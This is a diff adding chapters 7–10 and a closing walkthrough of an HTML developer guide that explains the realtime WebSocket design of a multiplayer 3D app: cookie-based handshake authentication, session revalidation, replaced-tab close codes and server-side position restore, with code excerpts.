+  stole stays valid until it expires (up to 7 days). Revisit in Phase 2.</div>
+</section>
+
+<!-- ============================================================ -->
+<section class="newpage">
+  <h2>7 · How <code>/rt</code> knows who you are</h2>
+  <p class="q">How does the server know who is on the other end of a <code>/rt</code>
+  WebSocket, given that the client never sends a token in a message?</p>
+
+  <div class="answer"><strong>Answer.</strong> A WebSocket starts life as a normal HTTP
+  request (with an <code>Upgrade: websocket</code> header), and the browser attaches our
+  cookies to it like any other request. Before accepting the upgrade, the server reads the
+  session cookie, verifies the JWT and loads the user from Postgres. Invalid means
+  <code>HTTP 401</code>, and no WebSocket is ever created. Valid means the user is attached
+  to the <code>Connection</code> object, and every later message on that socket is known
+  to be from that user.</div>
+
+  <h3>The handshake, step by step</h3>
+<pre><code>GET /rt HTTP/1.1                         ← browser, to localhost:5173 (Vite forwards /rt to :3000)
+Upgrade: websocket
+Cookie: aurahouse_session=eyJhbGciOi...   ← attached by the browser, not by our code
+
+HTTP/1.1 101 Switching Protocols          ← valid user: from here on it's a WebSocket
+   or
+HTTP/1.1 401 Unauthorized                 ← not logged in: socket closed, nothing else</code></pre>
+<pre><code>// apps/server/src/core/realtime.ts:130 (trimmed)
+async function authenticate(req) {
+  const token = app.parseCookie(req.headers.cookie ?? "")[SESSION_COOKIE];
+  const userId = await ctx.sessions.verifySession(token);       // same check as GET /api/auth/me
+  if (!userId) return null;
+  const row = await ctx.db.user.findUnique({ where: { id: userId }, select: {...} });
+  if (!row) return null;                                        // deleted user = logged out
+  return { id: row.id, displayName: row.displayName, appearance };
+}
+// in the "upgrade" handler
+if (!user) { refuse(socket, 401, "Unauthorized"); return; }    // :118
+wss.handleUpgrade(req, socket, head, (ws) =&gt; onConnection(ws, user));</code></pre>
+
+  <h3>Why the identity sits on the socket, not in messages</h3>
+  <p>Every handler gets <code>(msg, conn, ctx)</code> and reads <code>conn.user.id</code>.
+  No message has a "from user" field. If one did, a client could put anyone's id there.
+  Identity is decided once, by the server, from a signed token, and then it's simply a
+  fact about that socket. That's Rule 4 ("the server is the authority; the client only
+  asks") applied to identity.</p>
+
+  <h3>Why a cookie, and not a token in the URL or a header?</h3>
+  <ul>
+    <li>The browser's <code>WebSocket</code> API <strong>can't set custom headers</strong>.
+    You can't add <code>Authorization: Bearer …</code>. The only built-in options are
+    cookies or the URL.</li>
+    <li><code>/rt?token=…</code> would put the token into server logs, proxy logs and
+    browser history. Our JavaScript also <em>can't</em> read the httpOnly cookie to copy
+    it into a URL, which is the whole point of chapter 6.</li>
+    <li>Cookies just work, because the Vite proxy makes the page and <code>/rt</code> the
+    same origin (<code>localhost:5173</code>).</li>
+  </ul>
+
+  <h3>Why refuse before the upgrade?</h3>
+  <p>Refusing during the HTTP step costs almost nothing, and a refused client can't send a
+  single WebSocket message. Accepting and then closing would mean, for a moment, an
+  anonymous socket inside the message router (ADR 0006).</p>
+  <div class="box"><strong>Edge cases worth knowing.</strong> The token is checked
+  <em>once</em>. If it expires while you're connected, the socket stays until it drops, and
+  the reconnect is then refused (chapter 8). And <code>displayName</code> /
+  <code>appearance</code> are loaded at the handshake. When you change your look, the
+  avatar feature updates <code>conn.user</code> in memory, so newcomers see the new look
+  without a database query.</div>
+</section>
+
+<!-- ============================================================ -->
+<section class="newpage">
+  <h2>8 · "Logged out" or "server down"?</h2>
+  <p class="q">When the WebSocket handshake is refused, the browser can't see the HTTP
+  status. How does the client find out whether it was logged out or the server is just
+  down?</p>
+
+  <div class="answer"><strong>Answer.</strong> It asks a different way. If a socket closes
+  without ever having opened, <code>net.ts</code> calls <code>revalidateSession()</code>,
+  which requests <code>GET /api/auth/me</code>. A normal HTTP request <em>does</em> show its
+  status. <code>401</code> means "not logged in": the app switches to the login screen,
+  which also stops the reconnect loop. Anything else (network error, 5xx) means "can't tell
+  right now": stay in the app and keep retrying.</div>
+
+  <h3>Why the browser hides it</h3>
+  <p>A failed handshake gives page code only an <code>error</code> event with no details,
+  then <code>close</code> with code <code>1006</code> ("abnormal closure"). That's the same
+  for "401", "server down" and "no such host". It's deliberate: if pages could read
+  handshake results, a malicious page could use WebSockets to probe your local network and
+  learn which machines and ports exist.</p>
+
+  <h3>The code path</h3>
+<pre><code>// apps/client/src/core/net.ts (trimmed)
+ws.onopen  = () =&gt; { opened = true; attempt = 0; ... status "open" };
+ws.onclose = (event) =&gt; {
+  if (stopped) return;                                   // we closed it on purpose (logout)
+  if (event.code === RT_CLOSE_REPLACED) { ...; return; } // chapter 9
+  if (!opened) void revalidateSession();                 // :88  never opened? ask /me
+  attempt += 1;
+  const delay = Math.min(1000 * 2 ** (attempt - 1), 10_000);   // :90  1, 2, 4, 8, 10, 10 … s
+  retryTimer = setTimeout(open, delay);
+};
+
+// apps/client/src/core/session.ts:60
+export async function revalidateSession() {
+  try { await apiGet("/api/auth/me"); }
+  catch (err) {
+    if (err instanceof ApiError &amp;&amp; err.status === 401)
+      useSessionStore.setState({ status: "loggedOut", me: null });
+  }                                                      // anything else: change nothing
+}</code></pre>
+
+  <h3>How setting a store stops a network loop</h3>
+  <p>Nothing in <code>revalidateSession</code> touches the socket. It just sets
+  <code>status: "loggedOut"</code>. React then renders the login screen instead of the app,
+  which <em>unmounts</em> <code>FeatureHost</code>. Its <code>useEffect</code> cleanup is
+  the function <code>connectNet</code> returned, which sets <code>stopped = true</code>,
+  clears the retry timer and closes the socket. State flows down and effects clean up after
+  themselves, so nobody has to remember to "stop the loop".</p>
+
+  <h3>Why exponential backoff?</h3>
+  <p>When the server restarts, every open browser loses its socket at the same moment. If
+  all of them retried every 100 ms, the server would get a stampede of handshakes (each
+  costing a database query) just as it comes up. That's a "thundering herd". Doubling the
+  wait spreads them out, and the 10 s cap keeps the wait short enough for a person.</p>
+  <div class="box"><strong>Why not <code>checkSession()</code>?</strong> It's the one used
+  on page load, and it first sets status to <code>"checking"</code>, which would flash
+  "Loading…" over the 3D scene on every failed retry. <code>revalidateSession</code> is the
+  quiet version: it changes the screen only when the answer is a definite 401.</div>
+</section>
+
+<!-- ============================================================ -->
+<section class="newpage">
+  <h2>9 · A replaced tab stays disconnected</h2>
+  <p class="q">When the server closes a tab with <code>RT_CLOSE_REPLACED</code>, why doesn't
+  that tab reconnect automatically like it does after other disconnects?</p>
+
+  <div class="answer"><strong>Answer.</strong> Because the two tabs would fight forever.
+  The rule is "one avatar per user, the newest tab wins". If the kicked tab A reconnected,
+  <em>it</em> would be the newest and kick tab B. B would reconnect and kick A, and so on,
+  every second or two, forever. So the server closes with a special code, and the client
+  treats that code as "stay off until the user clicks <em>Use here</em>".</div>
+
+  <h3>Close codes</h3>
+  <p>When a WebSocket closes, it can carry a number and a short reason. 1000–2999 are
+  reserved by the WebSocket standard (1000 normal, 1006 abnormal, 1009 message too big…),
+  3000–3999 are for libraries, and <strong>4000–4999 are for applications</strong>. We
+  defined our own in <code>packages/protocol/src/rt.ts:33</code>:
+  <code>RT_CLOSE_REPLACED = 4001</code>. Both sides import that one constant.</p>
+
+  <h3>Server side (<code>apps/server/src/features/presence/index.ts:56</code>)</h3>
+<pre><code>function replaceOlderTabs(room, conn) {
+  for (const other of room.members()) {
+    if (other.id === conn.id || other.user.id !== conn.user.id) continue;   // same user, other tab
+    room.leave(other);                                       // out of the Room first...
+    other.close(RT_CLOSE_REPLACED, "opened in another tab"); // ...then tell it why
+  }
+}
+// presence:join handler: replaceOlderTabs(room, conn); room.join(conn);</code></pre>
+  <p>The order matters. Leaving <em>before</em> joining means nobody, including the new
+  tab, ever sees two avatars of you, even for one tick.</p>
+
+  <h3>Client side</h3>
+  <p>In <code>net.ts</code>, <code>onclose</code> checks the code first: replaced → status
+  <code>"replaced"</code>, no retry timer. <code>ReplacedNotice</code> shows the message and
+  a <em>Use here</em> button, which calls <code>reconnectNet()</code>. A fresh connection
+  then joins, and now the <em>other</em> tab gets replaced. A person decides, not a loop.</p>
+
+  <h3>A sneaky hole that's also closed</h3>
+  <p>Closing takes a moment. Between "server calls close" and "socket closed", the old tab
+  could still send a message, such as another <code>presence:join</code> that kicks the new
+  tab. So the gateway ignores everything from a socket that is no longer open:</p>
+<pre><code>// realtime.ts, first line of ws.on("message")
+if (ws.readyState !== ws.OPEN) return;</code></pre>
+
+  <h3>Why one avatar per user at all?</h3>
+  <ul>
+    <li>The member list would show you twice, and proximity voice (Phase 3) would hear you twice.</li>
+    <li>Task 10's position restore (chapter 10) remembers one pose <em>per user</em>, which
+    only makes sense if there's one of you.</li>
+    <li>It also makes a reconnect clean: if the server still holds your old, half-dead
+    connection when you come back, "newest tab wins" removes it, so you never collide with
+    your own ghost.</li>
+  </ul>
+</section>
+
+<!-- ============================================================ -->
+<section class="newpage">
+  <h2>10 · Restored positions: per user, chosen by the server</h2>
+  <p class="q">Restored positions are remembered by user id, not connection id, and the
+  client never sends "put me here". Why both choices?</p>
+
+  <div class="answer"><strong>Answer.</strong> <strong>User id</strong>, because a reconnect,
+  a reload or a new tab is a <em>new connection</em> with a new random id, but the same
+  person. Something keyed by connection id would never be found again.
+  <strong>Server-chosen</strong>, because the server is the authority. If the client could
+  say "put me at (x, z)", every reconnect would be a free teleport that skips the movement
+  budget. The server only remembers poses it already <em>accepted</em>, so a restored spot is
+  one you really walked to.</div>
+
+  <h3>Two kinds of id</h3>
+  <table>
+    <tr><th></th><th>Connection (member) id</th><th>User id</th></tr>
+    <tr><td>Made by</td><td><code>randomUUID()</code> in <code>onConnection</code></td><td>Postgres, at register</td></tr>
+    <tr><td>Lives</td><td>As long as one socket</td><td>Forever</td></tr>
+    <tr><td>Used for</td><td>Who's who in a Room, snapshots, budgets</td><td>Login, "one avatar per user", restore</td></tr>
+  </table>
+
+  <h3>The exploit we avoided</h3>
+  <p>Picture the other design: <code>presence:join</code> carrying
+  <code>{ position: {x, z} }</code> "so I come back where I was". A cheater writes a tiny
+  script: disconnect, reconnect with any position inside the Space, and repeat. Instant
+  travel, no budget. Checking "is it inside the bounds?" doesn't help, because the whole
+  Space is inside the bounds. The only safe source for the restore point is the server's own
+  record.</p>
+
+  <h3>How it works (<code>apps/server/src/features/movement/index.ts</code>)</h3>
+<pre><code>type LastPose = { spaceId: string; pose: Pose; leftAt: number | null };
+const lastPoses = new Map&lt;string, LastPose&gt;();            // user id → last accepted pose
+
+// movement:update, after all checks passed (:134)
+lastPoses.set(conn.user.id, { spaceId: room.id, pose: next, leftAt: null });
+
+// room:leave (:171): start the countdown, sweep expired entries
+entry.leftAt = Date.now();
+
+// room:join (:139): the Room has just put us at spawn
+if (entry &amp;&amp; entry.spaceId === room.id &amp;&amp; isFresh(entry, now) &amp;&amp; isInside(entry.pose.position, room)) {
+  room.setPose(conn, entry.pose);
+}
+conn.send({ type: "movement:snapshot", ..., self: room.poseOf(conn) });   // tell the client
+changed.add(conn.id);                                                       // others: next tick</code></pre>
+  <ul>
+    <li><strong>Three checks before restoring:</strong> same Space (Phase 2 will have many),
+    still fresh (<code>MOVE_RESTORE_SECONDS</code>, default 300), and still inside the
+    bounds (in case the Space was made smaller).</li>
+    <li><strong>No flash at spawn for others.</strong> <code>room.join</code> runs all join
+    hooks in one go, without waiting. The restore happens in that same go, and others only
+    hear about you on the next tick, by which time you're already at the restored pose.</li>
+    <li><strong>The client side reuses the correction mailbox.</strong> The <code>self</code>
+    field goes to <code>setCorrection</code>, and your avatar's first frame jumps there,
+    camera included. The join snapshot <em>always</em> carries <code>self</code> (spawn or
+    restored), so a stale correction from before the disconnect is always overwritten.</li>
+    <li><strong>No leak.</strong> Every <code>room:leave</code> sweeps out entries whose
+    countdown ran out, so the map can't grow forever.</li>
+  </ul>
+
+  <h3>Why memory and not Postgres?</h3>
+  <p>Rule 6: per-frame state stays in memory, and anything worth keeping goes through the
+  HTTP API to Postgres. A pose that changes 15 times a second is per-frame state. Writing it
+  to the database that often would be wasteful. The trade-off, written down in ADR 0010: a
+  server restart forgets everyone's spot. If "come back where you left off, even days later"
+  becomes a feature, the server would save the pose once on leave, not on every move.</p>
+</section>
+
+<!-- ============================================================ -->
+<section class="newpage">
+  <h2>Putting it together: one reconnect, end to end</h2>
+  <p>Your laptop sleeps in the far corner of the Lobby, while your friend is in the Lobby
+  too. Here is everything that happens, and the chapter that explains each step.</p>
+  <ol>
+    <li><strong>The link goes silent.</strong> No close frame. The server still thinks you're
+    there, and your friend sees you standing in the corner. (5)</li>
+    <li><strong>Heartbeat, round 1:</strong> ping sent, no pong. <strong>Round 2</strong>
+    (≤ 20 s): <code>no pong, terminating</code>. (5)</li>
+    <li><strong>Cleanup:</strong> <code>close</code> event → <code>leaveAll</code> →
+    <code>room:leave</code> hooks. Presence broadcasts <code>presence:leave</code>. Movement
+    puts your id in <code>left</code> and starts your <code>lastPoses</code> countdown. (5, 10)</li>
+    <li><strong>Your friend's screen:</strong> the next snapshot (≤ 50 ms) has
+    <code>left: [your id]</code>, and your avatar disappears. (4)</li>
+    <li><strong>You wake the laptop.</strong> The browser finds its socket dead →
+    <code>onclose</code> → status <code>"reconnecting"</code>. The presence HUD clears the
+    Space, so your scene empties: no stale avatars on <em>your</em> side either. (8)</li>
+    <li><strong>Retry</strong> after 1 s. The handshake carries your cookie, the server
+    verifies it and creates a new connection with a <em>new</em> id but the same user. (7)</li>
+    <li><strong>Status <code>"open"</code></strong> → the presence HUD sends
+    <code>presence:join</code>. If an old connection of yours were somehow still inside,
+    "newest tab wins" would remove it first. (9)</li>
+    <li><strong><code>room.join</code></strong> puts you at spawn, then movement's join hook
+    finds your fresh <code>lastPoses</code> entry and moves you back to the corner. (10)</li>
+    <li><strong>You receive</strong> <code>presence:state</code> (the Space and everyone in
+    it) and a snapshot of everyone else, with <code>self</code> = the corner. Your avatar
+    mounts and jumps there on its first frame. Your friend's avatar slides in, 100 ms in the
+    past. (3, 10)</li>
+    <li><strong>Next tick:</strong> your friend's snapshot contains you, already in the
+    corner. You walk off. Your client predicts every step, the server checks each one
+    against your fresh budget, and nobody is corrected. (1, 2)</li>
+  </ol>
+  <div class="box"><strong>What this shows about the design.</strong> Each piece is small
+  and lives in one place. Core handles sockets, the heartbeat and Rooms. Presence handles
+  who's here, movement handles where they stand, and the client store drives what's
+  rendered. Task 10 added a heartbeat to core and a map to movement, and every other step in
+  this story already existed. That's Rules 1, 2 and 8 paying off.</div>
+
+  <h3>Try it yourself</h3>
+  <ul>
+    <li><strong>Watch the ghost die:</strong> run the ghost script from task 10 and read the
+    server log.</li>
+    <li><strong>See a correction:</strong> in DevTools on one window, run
+    <code>new WebSocket("ws://" + location.host + "/rt")</code>, wait for it to open, and
+    send <code>{"type":"presence:join"}</code>. That replaces your tab (chapter 9). Then send
+    a <code>movement:update</code> 20 m away (still on the floor) and watch the
+    <code>too_fast</code> line in the server log; one outside the floor gives
+    <code>out_of_bounds</code>.</li>
+    <li><strong>Feel the delay:</strong> temporarily set <code>INTERPOLATION_DELAY_MS</code>
+    to 0 and watch the other avatar stutter, then to 1000 and watch it lag a second behind.
+    Put it back afterwards.</li>
+  </ul>
+</section>
+
+</body>
+</html>
